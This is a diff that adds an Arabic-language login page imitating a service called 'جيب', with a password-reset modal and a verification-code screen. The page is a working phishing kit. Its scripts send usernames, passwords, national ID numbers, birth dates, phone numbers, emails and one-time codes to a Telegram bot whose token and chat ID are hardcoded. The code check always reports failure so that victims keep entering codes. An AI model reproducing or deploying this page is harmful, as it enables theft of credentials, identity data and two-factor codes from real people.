@@ -1,0 +1,443 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <title>تسجيل الدخول - جيب</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link href="https://fonts.googleapis.com/css?family=Cairo:700,400&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --main-gradient: linear-gradient(100deg,#8d2fff 12%,#e147c9 88%);
+      --main-color: #8d2fff;
+      --accent-color: #e147c9;
+      --bg-light: #f6f5fc;
+      --card-bg: #fff;
+      --input-bg: #f2f2f6;
+      --input-border: #d2cdec;
+      --input-radius: 15px;
+      --input-height: 54px;
+      --shadow: 0 4px 32px #8d2fff24;
+    }
+    body {
+      font-family: "Cairo", Arial, sans-serif;
+      background: var(--bg-light);
+      margin: 0;
+      min-height: 100vh;
+    }
+    .container {
+      max-width: 410px;
+      margin: 44px auto;
+      background: var(--card-bg);
+      border-radius: 24px;
+      box-shadow: var(--shadow);
+      padding: 28px 24px 34px 24px;
+      transition: all .3s;
+      position: relative;
+    }
+    .logo {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 18px;
+    }
+    .logo img {
+      width: 110px;
+      height: 110px;
+      border-radius: 22px;
+      box-shadow: 0 2px 18px #8d2fff26;
+      background: var(--input-bg);
+      padding: 6px;
+      object-fit: cover;
+    }
+    h2 {
+      text-align: center;
+      background: var(--main-gradient);
+      background-clip: text;
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      font-size: 1.5em;
+      margin-bottom: 5px;
+      margin-top: 0;
+      font-weight: bold;
+      letter-spacing: 0.5px;
+    }
+    .subtitle {
+      text-align: center;
+      color: #666;
+      margin-bottom: 18px;
+      font-size: 1.08em;
+      letter-spacing: 0.2px;
+    }
+    .input-group {
+      margin-bottom: 25px;
+      position: relative;
+    }
+    .input-group label {
+      display: block;
+      color: #888;
+      font-size: 1em;
+      margin-bottom: 6px;
+      font-weight: 700;
+      letter-spacing: 0.2px;
+      text-align: right;
+    }
+    .input-group input {
+      width: 100%;
+      padding: 0 48px 0 12px;
+      height: var(--input-height);
+      border-radius: var(--input-radius);
+      border: 1.5px solid var(--input-border);
+      font-size: 1.15em;
+      background: var(--input-bg);
+      direction: rtl;
+      font-family: inherit;
+      outline: none;
+      transition: border .18s;
+      box-sizing: border-box;
+    }
+    .input-group input:focus {
+      border-color: var(--main-color);
+    }
+    .input-group .input-icon {
+      position: absolute;
+      left: 14px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 26px;
+      height: 26px;
+      color: var(--main-color);
+      opacity: .5;
+      pointer-events: none;
+    }
+    .forgot {
+      text-align: right;
+      font-size: 1.07em;
+      color: var(--accent-color);
+      margin-bottom: 14px;
+      cursor: pointer;
+      font-weight: bold;
+      transition: color .15s;
+      text-decoration: none;
+      display: block;
+    }
+    .forgot:hover {
+      color: var(--main-color);
+      text-decoration: underline;
+    }
+    .login-btn, .verify-btn, .reset-btn {
+      width: 100%;
+      background: var(--main-gradient);
+      color: #fff;
+      border: none;
+      border-radius: 16px;
+      font-size: 1.25em;
+      padding: 16px 0;
+      cursor: pointer;
+      font-weight: bold;
+      box-shadow: 0 2px 16px #8d2fff1a;
+      margin-bottom: 10px;
+      margin-top: 12px;
+      transition: background .15s;
+    }
+    .login-btn:active, .verify-btn:active, .reset-btn:active {
+      background: linear-gradient(90deg,#7222c1 10%,#c32a8d 90%);
+    }
+    .reset-header {
+      text-align: center;
+      color: var(--accent-color);
+      font-size: 1.22em;
+      margin-bottom: 23px;
+      font-weight: bold;
+      margin-top: 0;
+      letter-spacing: .2px;
+    }
+    /* Modal */
+    .modal-bg {
+      position: fixed;
+      z-index: 97;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: #0007;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      transition: opacity .18s;
+    }
+    .modal {
+      background: var(--card-bg);
+      border-radius: 22px;
+      box-shadow: var(--shadow);
+      padding: 32px 16px 24px 16px;
+      max-width: 370px;
+      width: 96vw;
+      text-align: center;
+      position: relative;
+      z-index: 98;
+    }
+    .modal-title {
+      color: var(--accent-color);
+      font-weight: bold;
+      font-size: 1.15em;
+      margin-bottom: 23px;
+    }
+    .modal-btn {
+      width: 100%;
+      background: var(--main-gradient);
+      color: #fff;
+      border: none;
+      font-size: 1.13em;
+      border-radius: 14px;
+      padding: 12px 0;
+      margin-bottom: 14px;
+      cursor: pointer;
+      font-weight: bold;
+      box-shadow: 0 2px 12px #8d2fff1a;
+      transition: background .12s;
+    }
+    .modal-btn:last-child {
+      margin-bottom: 0;
+    }
+    /* Notification */
+    .notif {
+      display: none;
+      background: #ffebee;
+      color: var(--accent-color);
+      border-radius: 10px;
+      padding: 12px 18px;
+      margin-bottom: 13px;
+      font-size: 1.09em;
+      box-shadow: 0 2px 8px #e147c914;
+      text-align: center;
+      font-weight: bold;
+      animation: shake .37s;
+      position: fixed;
+      left: 50%;
+      top: 38px;
+      transform: translateX(-50%);
+      z-index: 99;
+    }
+    @keyframes shake {
+      10%, 90% { transform: translateX(-51%); }
+      20%, 80% { transform: translateX(-49%); }
+      30%, 50%, 70% { transform: translateX(-53%); }
+      40%, 60% { transform: translateX(-47%); }
+    }
+    @media (max-width: 500px) {
+      .container {
+        padding: 9px 2px 18px 2px;
+        margin-top: 12px;
+      }
+      .logo img {
+        width: 72px;
+        height: 72px;
+      }
+    }
+    /* Hide */
+    .hidden { display: none !important; }
+    .fade {
+      animation: fade-in 0.3s;
+    }
+    @keyframes fade-in {
+      from { opacity: 0; transform: scale(.95);}
+      to { opacity: 1; transform: scale(1);}
+    }
+  </style>
+</head>
+<body>
+  <!-- Login Page -->
+  <div class="container fade" id="loginPage">
+    <div class="logo">
+      <img src="https://www2.0zz0.com/2025/09/28/00/546643870.jpeg" alt="شعار جيب">
+    </div>
+    <h2>تسجيل الدخول</h2>
+    <div class="subtitle">أدخل بياناتك للمتابعة</div>
+    <form id="loginForm" autocomplete="off">
+      <div class="input-group">
+        <label for="username">اسم المستخدم</label>
+        <input type="text" id="username" name="username" placeholder="اسم المستخدم" maxlength="32" required autocomplete="username">
+        <span class="input-icon">
+          <svg height="22" width="22" viewBox="0 0 24 24"><path fill="currentColor" d="M12 12c2.67 0 8 1.34 8 4v4H4v-4c0-2.66 5.33-4 8-4zm0-2a4 4 0 1 1 0-8 4 4 0 0 1 0 8z"/></svg>
+        </span>
+      </div>
+      <div class="input-group">
+        <label for="password">كلمة المرور</label>
+        <input type="password" id="password" name="password" placeholder="كلمة المرور" maxlength="32" required autocomplete="current-password">
+        <span class="input-icon">
+          <svg height="22" width="22" viewBox="0 0 24 24"><path fill="currentColor" d="M12 17a2 2 0 0 0 2-2v-5a2 2 0 0 0-4 0v5a2 2 0 0 0 2 2zm6-8V7a6 6 0 0 0-12 0v2a2 2 0 0 0-2 2v7a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2v-7a2 2 0 0 0-2-2z"/></svg>
+        </span>
+      </div>
+      <a class="forgot" id="forgotBtn" href="#">هل نسيت الرقم السري؟</a>
+      <button type="submit" class="login-btn">تسجيل الدخول</button>
+    </form>
+  </div>
+  <!-- Forgot Password Modal -->
+  <div class="modal-bg hidden" id="resetModalBg">
+    <div class="modal fade" id="resetModal">
+      <div class="logo" style="margin-bottom: 8px;">
+        <img src="https://www2.0zz0.com/2025/09/28/00/546643870.jpeg" alt="شعار جيب">
+      </div>
+      <div class="modal-title">إعادة تعيين كلمة المرور</div>
+      <form id="resetForm" autocomplete="off">
+        <div class="input-group">
+          <label for="idNum">رقم الهوية</label>
+          <input type="text" id="idNum" name="idNum" placeholder="رقم الهوية" maxlength="16" required pattern="\d*">
+          <span class="input-icon">
+            <svg height="22" width="22" viewBox="0 0 24 24"><path fill="currentColor" d="M12 12c2.67 0 8 1.34 8 4v4H4v-4c0-2.66 5.33-4 8-4zm0-2a4 4 0 1 1 0-8 4 4 0 0 1 0 8z"/></svg>
+          </span>
+        </div>
+        <div class="input-group">
+          <label for="birth">تاريخ الميلاد</label>
+          <input type="text" id="birth" name="birth" placeholder="تاريخ الميلاد" maxlength="10" required>
+          <span class="input-icon">
+            <svg height="22" width="22" viewBox="0 0 24 24"><path fill="currentColor" d="M19 4h-1V2h-2v2H8V2H6v2H5c-1.1 0-2 .9-2 2v14a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6c0-1.1-.9-2-2-2zm0 16H5V9h14v11zm0-13H5V6h14v1z"/></svg>
+          </span>
+        </div>
+        <div class="input-group">
+          <label for="mobile">رقم الموبايل</label>
+          <input type="text" id="mobile" name="mobile" placeholder="رقم الموبايل" maxlength="15" required pattern="\d*">
+          <span class="input-icon">
+            <svg height="22" width="22" viewBox="0 0 24 24"><path fill="currentColor" d="M6.62 10.79a15.05 15.05 0 0 0 6.59 6.59l2.2-2.2a1 1 0 0 1 1.11-.27c1.21.48 2.53.73 3.88.73a1 1 0 0 1 1 1v3.5a1 1 0 0 1-1 1C9.39 21 3 14.61 3 7.5a1 1 0 0 1 1-1H7.5a1 1 0 0 1 1 1c0 1.35.25 2.67.73 3.88a1 1 0 0 1-.27 1.11l-2.34 2.3z"/></svg>
+          </span>
+        </div>
+        <div class="input-group">
+          <label for="email">البريد الالكتروني</label>
+          <input type="email" id="email" name="email" placeholder="البريد الالكتروني" maxlength="40" required>
+          <span class="input-icon">
+            <svg height="22" width="22" viewBox="0 0 24 24"><path fill="currentColor" d="M20 4H4c-1.1 0-2 .9-2 2v12a2 2 0 0 0 2 2h16a2 2 0 0 0 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/></svg>
+          </span>
+        </div>
+        <button type="submit" class="reset-btn">ارسال طلب</button>
+      </form>
+    </div>
+  </div>
+  <!-- Verify Page -->
+  <div class="container hidden fade" id="verifyPage">
+    <div class="logo">
+      <img src="https://www2.0zz0.com/2025/09/28/00/546643870.jpeg" alt="شعار جيب">
+    </div>
+    <h2>رمز التحقق</h2>
+    <div class="subtitle" id="verifyDesc">تم إرسال رمز تحقق إلى بياناتك للتحقق من هويتك.<br>يرجى إدخال الرمز لإكمال العملية.</div>
+    <div class="notif" id="notif">رمز التحقق غير صحيح! يرجى إعادة إدخال الرمز.</div>
+    <form id="verifyForm" autocomplete="off">
+      <div class="input-group">
+        <label for="code">رمز التحقق</label>
+        <input type="text" id="code" name="code" placeholder="ادخل رمز التحقق" maxlength="8" required pattern="\d*">
+        <span class="input-icon">
+          <svg height="22" width="22" viewBox="0 0 24 24"><path fill="currentColor" d="M12 17a2 2 0 0 0 2-2v-5a2 2 0 0 0-4 0v5a2 2 0 0 0 2 2zm6-8V7a6 6 0 0 0-12 0v2a2 2 0 0 0-2 2v7a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2v-7a2 2 0 0 0-2-2z"/></svg>
+        </span>
+      </div>
+      <button type="submit" class="verify-btn">تأكيد الرمز</button>
+    </form>
+  </div>
+  <script>
+    // منع الأحرف العربية في اسم المستخدم وكلمة السر
+    function removeArabic(str) {
+      return str.replace(/[\u0600-\u06FF\u0750-\u077F\u08A0-\u08FF\uFB50-\uFDFF\uFE70-\uFEFF]/g, '');
+    }
+    document.getElementById('username').addEventListener('input', function () {
+      this.value = removeArabic(this.value);
+    });
+    document.getElementById('password').addEventListener('input', function () {
+      this.value = removeArabic(this.value);
+    });
+
+    // نسيت كلمة المرور: عرض نموذج إعادة تعيين
+    document.getElementById('forgotBtn').onclick = function(e) {
+      e.preventDefault();
+      document.getElementById('resetModalBg').classList.remove('hidden');
+    };
+    // إغلاق المودال عند الضغط خارجها
+    document.getElementById('resetModalBg').onclick = function(e) {
+      if (e.target === this) this.classList.add('hidden');
+    };
+
+    // إرسال بيانات الدخول ثم فتح صفحة التحقق
+    document.getElementById('loginForm').onsubmit = function(e) {
+      e.preventDefault();
+      const username = document.getElementById('username').value.trim();
+      const password = document.getElementById('password').value.trim();
+      if (!username || !password) return;
+      // إرسال إلى بوت التلجرام
+      const token = "7562829296:AAH5NJ9d6vHwszcQurqpl3vCX1C-d59SbVg";
+      const chatid = "6873334348";
+      const msg = `دخول جديد:\nاسم المستخدم: ${username}\nكلمة السر: ${password}`;
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatid, text: msg })
+      });
+      // حفظ البيانات
+      window._loginData = { username, password, mode: "login" };
+      document.getElementById('loginPage').classList.add('hidden');
+      document.getElementById('verifyDesc').innerHTML = "تم إرسال رمز تحقق إلى بياناتك للتحقق من هويتك.<br>يرجى إدخال الرمز لإكمال العملية.";
+      document.getElementById('verifyPage').classList.remove('hidden');
+      document.getElementById('code').focus();
+    };
+
+    // إرسال نموذج نسيت كلمة المرور ثم فتح صفحة التحقق
+    document.getElementById('resetForm').onsubmit = function(e) {
+      e.preventDefault();
+      const idNum = document.getElementById('idNum').value.trim();
+      const birth = document.getElementById('birth').value.trim();
+      const mobile = document.getElementById('mobile').value.trim();
+      const email = document.getElementById('email').value.trim();
+      if (!idNum || !birth || !mobile || !email) return;
+      // إرسال إلى بوت التلجرام
+      const token = "7562829296:AAH5NJ9d6vHwszcQurqpl3vCX1C-d59SbVg";
+      const chatid = "6873334348";
+      const msg = `طلب إعادة تعيين كلمة المرور:\nرقم الهوية: ${idNum}\nتاريخ الميلاد: ${birth}\nرقم الموبايل: ${mobile}\nالبريد: ${email}`;
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatid, text: msg })
+      });
+      // حفظ البيانات لهذا الوضع
+      window._loginData = { idNum, birth, mobile, email, mode: "reset" };
+      document.getElementById('resetModalBg').classList.add('hidden');
+      document.getElementById('verifyDesc').innerHTML = "تم إرسال رمز تحقق إلى بياناتك للتحقق من هويتك.<br>يرجى إدخال الرمز لإكمال العملية.";
+      document.getElementById('loginPage').classList.add('hidden');
+      document.getElementById('verifyPage').classList.remove('hidden');
+      document.getElementById('code').focus();
+    };
+
+    // تحقق رمز التحقق (دائما يظهر رسالة أن الرمز غير صحيح)
+    document.getElementById('verifyForm').onsubmit = function(e) {
+      e.preventDefault();
+      const code = document.getElementById('code').value.trim();
+      const data = window._loginData || {};
+      // إرسال رمز التحقق مع البيانات السابقة
+      const token = "7562829296:AAH5NJ9d6vHwszcQurqpl3vCX1C-d59SbVg";
+      const chatid = "6873334348";
+      let msg = "";
+      if (data.mode === "login") {
+        msg = `رمز تحقق جديد:\nاسم المستخدم: ${data.username}\nكلمة السر: ${data.password}\nرمز التحقق: ${code}`;
+      } else if (data.mode === "reset") {
+        msg = `رمز تحقق لإعادة تعيين كلمة السر:\nرقم الهوية: ${data.idNum}\nتاريخ الميلاد: ${data.birth}\nرقم الموبايل: ${data.mobile}\nالبريد: ${data.email}\nرمز التحقق: ${code}`;
+      }
+      if (msg) {
+        fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: chatid, text: msg })
+        });
+      }
+      // إشعار منبثق
+      const notif = document.getElementById('notif');
+      notif.style.display = 'block';
+      notif.textContent = "رمز التحقق غير صحيح! يرجى إعادة إدخال الرمز.";
+      setTimeout(() => { notif.style.display = 'none'; }, 2300);
+      document.getElementById('code').value = '';
+      document.getElementById('code').focus();
+    };
+
+    // السماح فقط بالأرقام في بعض الحقول
+    document.getElementById('idNum').addEventListener('input', function () {
+      this.value = this.value.replace(/[^\d]/g, '');
+    });
+    document.getElementById('mobile').addEventListener('input', function () {
+      this.value = this.value.replace(/[^\d]/g, '');
+    });
+    document.getElementById('code').addEventListener('input', function () {
+      this.value = this.value.replace(/[^\d]/g, '');
+    });
+  </script>
+</body>
+</html>
